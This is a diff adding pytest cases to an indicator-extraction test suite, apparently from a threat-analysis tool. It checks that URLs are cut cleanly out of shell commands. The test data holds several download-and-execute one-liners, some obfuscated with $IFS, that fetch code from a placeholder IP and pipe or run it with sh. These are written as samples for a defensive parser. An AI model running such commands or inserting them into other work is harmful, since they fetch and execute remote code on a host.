@@ -255,6 +255,21 @@ class TestIndicatorExtraction:
         ]
         assert extract_urls("http://example.test/wiki/A_(b)") == ["http://example.test/wiki/A_(b)"]
 
+    @pytest.mark.parametrize("line", [
+        "curl -s http://198.51.100.9/a|sh", "(curl -fsSL http://198.51.100.9/a||wget -q -O- http://198.51.100.9/a)|sh",
+        "cd /tmp;wget http://198.51.100.9/a;sh a", "$(cd /tmp;wget http://198.51.100.9/a&&sh a)", "wget${IFS}http://198.51.100.9/a${IFS}-O${IFS}/tmp/a",
+        "wget$IFS$9http://198.51.100.9/a$IFS$9-O-", "nohup curl http://198.51.100.9/a&", "bash -c 'curl http://198.51.100.9/a;id'",
+    ])
+    def test_a_url_ends_where_the_shell_ends_the_word(self, line):
+        from app.payloads import indicators
+
+        assert extract_urls(line) == ["http://198.51.100.9/a"]
+        assert [found["value"] for found in indicators.extract([(line, "strings")])["urls"]] == ["http://198.51.100.9/a"]
+
+    def test_a_quoted_url_is_taken_whole(self):
+        assert extract_urls("curl 'http://198.51.100.9/a;b=1|2?c=$(d)' -o x") == ["http://198.51.100.9/a;b=1|2?c=$(d)"]
+        assert extract_urls("curl http://198.51.100.9/a?b=1&c=2") == ["http://198.51.100.9/a?b=1&c=2"]
+
     def test_a_value_longer_than_the_column_is_cut_and_hashed(self):
         long_a, long_b = "http://x.test/" + "a" * 600, "http://x.test/" + "a" * 600 + "b"
         fitted_a, cut = fit_indicator_value(long_a)
